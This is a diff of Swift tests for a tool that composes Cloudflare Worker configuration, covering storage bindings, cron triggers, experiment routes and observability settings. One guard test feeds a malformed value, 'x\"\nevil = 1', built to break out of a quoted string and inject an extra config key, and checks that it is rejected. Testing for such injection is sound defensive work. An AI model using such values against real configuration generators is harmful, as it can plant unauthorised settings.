             siteName: "my-site", workers: [indieauthWorker, solidOidcWorker]
-        ).toml
-        #expect(toml.contains("binding = \"AUTH_DB\""))
-        #expect(toml.contains("OIDC_SIGNING_KEY"))
-        // Only one AUTH_DB block — solid-oidc must not emit a second, differently-keyed one.
-        #expect(toml.components(separatedBy: "binding = \"AUTH_DB\"").count == 2)
+        ).script()
+        #expect(script.contains(" AUTH_DB: bindings.d1("))
+        // Only one AUTH_DB binding.
+        #expect(script.components(separatedBy: " AUTH_DB: bindings.d1(").count == 2)
     }
 
     @Test("solid-pod emits its own Durable Object, R2 bucket, and GC cron trigger")
     func solidPodBindings() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [solidPodWorker]
-        ).toml
-        #expect(toml.contains("name = \"POD\""))
-        #expect(toml.contains("class_name = \"SolidPodObject\""))
-        #expect(toml.contains("new_sqlite_classes = [\"SolidPodObject\"]"))
-        #expect(toml.contains("binding = \"BLOBS\""))
-        #expect(toml.contains("bucket_name = \"my-site-pod-blobs\""))
-        #expect(toml.contains("crons = [\"*/5 * * * *\"]"))
+        ).script()
+        #expect(script.contains("POD: bindings.durableObject("))
+        #expect(script.contains("exportName: \"SolidPodObject\""))
+        #expect(script.contains("SolidPodObject: exports.durableObject({ storage: \"sqlite\" })"))
+        #expect(script.contains("BLOBS: bindings.r2("))
+        #expect(script.contains("bindings.r2({ name: \"my-site-pod-blobs\" })"))
+        #expect(script.contains("triggers.scheduled({ schedule: \"*/5 * * * *\" })"))
         // Solid Pod's own R2 bucket must never be confused with Micropub's MEDIA bucket.
-        #expect(!toml.contains("binding = \"MEDIA\""))
+        #expect(!script.contains("MEDIA: bindings.r2("))
     }
 
     @Test("solid-pod's R2 bucket coexists with micropub's MEDIA bucket, distinctly named")
     func solidPodAndMicropubR2DontCollide() throws {
         let micropub = worker(WorkerComposition.micropubWorkerID, d1: true, kv: false, r2: true)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [solidPodWorker, micropub]
-        ).toml
-        #expect(toml.contains("binding = \"BLOBS\""))
-        #expect(toml.contains("bucket_name = \"my-site-pod-blobs\""))
-        #expect(toml.contains("binding = \"MEDIA\""))
-        #expect(toml.contains("bucket_name = \"my-site-media\""))
+        ).script()
+        #expect(script.contains("BLOBS: bindings.r2("))
+        #expect(script.contains("bindings.r2({ name: \"my-site-pod-blobs\" })"))
+        #expect(script.contains("MEDIA: bindings.r2("))
+        #expect(script.contains("bindings.r2({ name: \"my-site-media\" })"))
     }
 
-    @Test("webdav emits its WEBDAV_PEPPER secret comment and reuses solid-pod's DO/R2, no duplicates")
+    @Test("webdav reuses solid-pod's DO/R2, no duplicates")
     func webdavBindings() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [solidPodWorker, webdavWorker]
-        ).toml
-        #expect(toml.contains("WEBDAV_PEPPER"))
-        #expect(toml.components(separatedBy: "name = \"POD\"").count == 2)
-        #expect(toml.components(separatedBy: "binding = \"BLOBS\"").count == 2)
+        ).script()
+        #expect(script.components(separatedBy: "POD: bindings.durableObject(").count == 2)
+        #expect(script.components(separatedBy: "BLOBS: bindings.r2(").count == 2)
     }
 
-    @Test("solid-pod and activitypub Durable Objects each get their own migration tag")
-    func solidPodAndActivityPubMigrationTagsDontCollide() throws {
+    @Test("solid-pod and activitypub Durable Objects are both exported")
+    func solidPodAndActivityPubObjectsDontCollide() throws {
         let activitypub = worker(WorkerComposition.activitypubWorkerID, d1: false, kv: false, r2: false)
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [activitypub, solidPodWorker]
-        ).toml
-        #expect(toml.contains("tag = \"v1\""))
-        #expect(toml.contains("new_sqlite_classes = [\"ActivityPubObject\"]"))
-        #expect(toml.contains("tag = \"v2\""))
-        #expect(toml.contains("new_sqlite_classes = [\"SolidPodObject\"]"))
+        ).script()
+        #expect(script.contains("ActivityPubObject: exports.durableObject({ storage: \"sqlite\" })"))
+        #expect(script.contains("SolidPodObject: exports.durableObject({ storage: \"sqlite\" })"))
     }
 
     @Test("no solid-pod worker means no POD/BLOBS bindings or GC cron")
     func noSolidPodMeansNoBindings() throws {
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [indieauthWorker]).toml
-        #expect(!toml.contains("SolidPodObject"))
-        #expect(!toml.contains("BLOBS"))
-        #expect(!toml.contains("*/5 * * * *"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [indieauthWorker]).script()
+        #expect(!script.contains("SolidPodObject"))
+        #expect(!script.contains("BLOBS"))
+        #expect(!script.contains("*/5 * * * *"))
     }
 
     @Test("ProvisionedResources' inbox fields round-trip through Codable")
@@ -1027,47 +999,46 @@ struct WorkerCompositionTests {
 
     @Test("a running experiment on a static-only site composes a Worker for exactly its paths")
     func runningExperimentComposesWorker() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site",
             workers: [],
             experiments: [runningExperiment()]
-        ).toml
-        #expect(toml.contains("main = \"worker/worker.ts\""))
-        #expect(toml.contains("binding = \"ASSETS\""))
-        #expect(toml.contains(#"run_worker_first = ["/", "/contact/thanks/"]"#))
-        #expect(toml.contains("[[d1_databases]]"))
-        #expect(toml.contains("binding = \"EXPERIMENTS_DB\""))
-        #expect(toml.contains("migrations_dir = \"worker/migrations\""))
-        #expect(toml.contains("[observability]"))
+        ).script()
+        #expect(script.contains("entrypoint: \"../../worker/worker.ts\""))
+        #expect(script.contains("ASSETS: bindings.assets("))
+        #expect(script.contains(#"runWorkerFirst: ["/", "/contact/thanks/"]"#))
+        #expect(script.contains("bindings.d1("))
+        #expect(script.contains(" EXPERIMENTS_DB: bindings.d1("))
+        #expect(script.contains("observability: {"))
     }
 
     @Test("a draft experiment composes nothing")
     func draftExperimentComposesNothing() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site",
             workers: [],
             experiments: [runningExperiment(status: "draft")]
-        ).toml
-        #expect(!toml.contains("main ="))
-        #expect(!toml.contains("[[d1_databases]]"))
-        #expect(!toml.contains("run_worker_first"))
+        ).script()
+        #expect(!script.contains("entrypoint:"))
+        #expect(!script.contains("bindings.d1("))
+        #expect(!script.contains("runWorkerFirst"))
     }
 
-    @Test("a client-side goal adds the shared beacon endpoint to run_worker_first")
+    @Test("a client-side goal adds the shared beacon endpoint to runWorkerFirst")
     func clientSideGoalAddsBeaconEndpoint() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site",
             workers: [],
             experiments: [runningExperiment(goalKind: "scroll", goalPath: nil)]
-        ).toml
-        #expect(toml.contains(#"run_worker_first = ["/", "/x/goal"]"#))
+        ).script()
+        #expect(script.contains(#"runWorkerFirst: ["/", "/x/goal"]"#))
     }
 
     @Test("an experiment path colliding with an active route claim throws")
     func experimentPathCollisionThrows() {
         let claim = WorkerRouteClaim(path: "/micropub", match: .exact, methods: ["POST"], handler: "micropub")
         #expect(throws: (any Error).self) {
-            try WorkerComposition.generateWranglerToml(
+            try WorkerComposition.compose(
                 siteName: "my-site",
                 workers: [],
                 routeClaims: [claim],
@@ -1078,57 +1049,50 @@ struct WorkerCompositionTests {
 
     @Test("an experiment page of \"/\" is accepted even though a catalog route claim could never claim it")
     func experimentPageRootAccepted() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [], experiments: [runningExperiment(page: "/")]
-        ).toml
-        #expect(toml.contains("run_worker_first"))
+        ).script()
+        #expect(script.contains("runWorkerFirst"))
     }
 
-    @Test("generateWranglerToml returns the computed run_worker_first route set")
+    @Test("compose returns the computed runWorkerFirst route set")
     func returnsEffectiveRoutes() throws {
-        let config = try WorkerComposition.generateWranglerToml(
+        let config = try WorkerComposition.compose(
             siteName: "site", workers: [indieauthWorker],
             routeClaims: [WorkerRouteClaim(path: "/token", match: .exact, methods: ["POST"], handler: "indieauth")])
         #expect(config.effectiveRoutes.contains("/token"))
-        #expect(config.toml.contains("run_worker_first = [\"/token\"]"))
+        #expect(try config.script().contains("runWorkerFirst: [\"/token\"]"))
     }
 
-    @Test("generateWranglerToml echoes the resources it was given")
+    @Test("compose echoes the resources it was given")
     func echoesResources() throws {
         let resources = WorkerComposition.ProvisionedResources(d1DatabaseID: "abc-123")
-        let config = try WorkerComposition.generateWranglerToml(
+        let config = try WorkerComposition.compose(
             siteName: "site", workers: [indieauthWorker], resources: resources)
         #expect(config.resources == resources)
     }
 
     // MARK: Workers Issues (#2095)
 
-    @Test("issuesEnabled emits an [observability.issues] sub-table after [observability]")
-    func issuesEnabledEmitsSubTable() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+    @Test("issuesEnabled turns on issues under observability")
+    func issuesEnabledEmitsSetting() throws {
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [indieauthWorker], issuesEnabled: true
-        ).toml
-        #expect(toml.contains("""
-            [observability]
-            enabled = true
-            head_sampling_rate = 1
-
-            [observability.issues]
-            enabled = true
-            """))
+        ).script()
+        #expect(script.contains("observability: { enabled: true, headSamplingRate: 1, issues: { enabled: true } },"))
     }
 
     @Test("issuesEnabled defaults to off, leaving the observability block unchanged")
     func issuesDisabledByDefault() throws {
-        let toml = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [indieauthWorker]).toml
-        #expect(toml.contains("[observability]"))
-        #expect(!toml.contains("[observability.issues]"))
+        let script = try WorkerComposition.compose(siteName: "my-site", workers: [indieauthWorker]).script()
+        #expect(script.contains("observability: {"))
+        #expect(!script.contains("issues:"))
     }
 
     @Test("issuesEnabled on a static-only site composes nothing — there is no Worker to watch")
     func issuesEnabledStaticOnlyIsInert() throws {
-        let off = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: []).toml
-        let on = try WorkerComposition.generateWranglerToml(siteName: "my-site", workers: [], issuesEnabled: true).toml
+        let off = try WorkerComposition.compose(siteName: "my-site", workers: []).script()
+        let on = try WorkerComposition.compose(siteName: "my-site", workers: [], issuesEnabled: true).script()
         #expect(on == off)
         #expect(!on.contains("observability"))
     }
@@ -1137,24 +1101,24 @@ struct WorkerCompositionTests {
 
     static let proof = String(repeating: "ab", count: 32)
 
-    @Test("issuesProof is served as ANGLESITE_ISSUES_PROOF alongside [observability.issues]")
+    @Test("issuesProof is served as ANGLESITE_ISSUES_PROOF")
     func issuesProofVar() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [indieauthWorker], issuesEnabled: true, issuesProof: Self.proof
-        ).toml
-        #expect(toml.contains("ANGLESITE_ISSUES_PROOF = \"\(Self.proof)\""))
+        ).script()
+        #expect(script.contains("ANGLESITE_ISSUES_PROOF: bindings.text(\"\(Self.proof)\")"))
     }
 
     @Test("no proof var when Issues is off, without a Worker, or for a malformed value")
     func issuesProofVarGuards() throws {
-        let off = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [indieauthWorker], issuesEnabled: false, issuesProof: Self.proof).toml
-        let staticOnly = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [], issuesEnabled: true, issuesProof: Self.proof).toml
-        let malformed = try WorkerComposition.generateWranglerToml(
-            siteName: "my-site", workers: [indieauthWorker], issuesEnabled: true, issuesProof: "x\"\nevil = 1").toml
-        for toml in [off, staticOnly, malformed] {
-            #expect(!toml.contains("ANGLESITE_ISSUES_PROOF"))
+        let off = try WorkerComposition.compose(
+            siteName: "my-site", workers: [indieauthWorker], issuesEnabled: false, issuesProof: Self.proof).script()
+        let staticOnly = try WorkerComposition.compose(
+            siteName: "my-site", workers: [], issuesEnabled: true, issuesProof: Self.proof).script()
+        let malformed = try WorkerComposition.compose(
+            siteName: "my-site", workers: [indieauthWorker], issuesEnabled: true, issuesProof: "x\"\nevil = 1").script()
+        for script in [off, staticOnly, malformed] {
+            #expect(!script.contains("ANGLESITE_ISSUES_PROOF"))
         }
     }
 
@@ -1169,12 +1133,12 @@ struct WorkerCompositionTests {
         #expect(WorkerRouteClaims.wellKnownClaims(on).count == 1)
     }
 
-    @Test("a claimed proof route reaches run_worker_first")
+    @Test("a claimed proof route reaches runWorkerFirst")
     func issuesProofRunWorkerFirst() throws {
-        let toml = try WorkerComposition.generateWranglerToml(
+        let script = try WorkerComposition.compose(
             siteName: "my-site", workers: [indieauthWorker],
             routeClaims: [WorkerComposition.issuesProofRouteClaim], issuesEnabled: true, issuesProof: Self.proof
-        ).toml
-        #expect(toml.contains("/.well-known/anglesite-issues-proof"))
+        ).script()
+        #expect(script.contains("/.well-known/anglesite-issues-proof"))
     }
 }
